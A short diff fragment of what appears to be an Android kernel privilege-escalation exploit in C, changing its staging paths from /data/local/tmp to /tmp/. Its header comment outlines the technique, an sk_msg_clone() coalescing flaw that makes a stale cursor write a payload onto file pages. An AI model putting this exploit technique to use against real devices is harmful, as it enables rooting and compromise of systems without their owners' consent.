@@ -9,7 +9,7 @@
 //   3. send() payload: sk_msg_clone() coalesces instead of adding a slot,
 //      the stale cursor wraps to slot 0 -> payload lands on the file pages.
 //
-// Runs as shell (uid=2000) from /data/local/tmp via adb.
+// Runs as shell (uid=2000) from /tmp/ via adb.
 #define _GNU_SOURCE
 #include <stdio.h>
 #include <stdlib.h>
@@ -630,7 +630,7 @@ extern uint32_t libcxx_ko_target_off;
 extern uint32_t libcxx_mutex_off;
 
 static char g_run_tag[24];   /* unique per-run marker suffix, e.g. "31415" */
-static const char *g_stage = "/data/local/tmp/dwroot";  /* overridable via argv[1] */
+static const char *g_stage = "/tmp//dwroot";  /* overridable via argv[1] */
 
 asm(
     ".section .rodata\n"
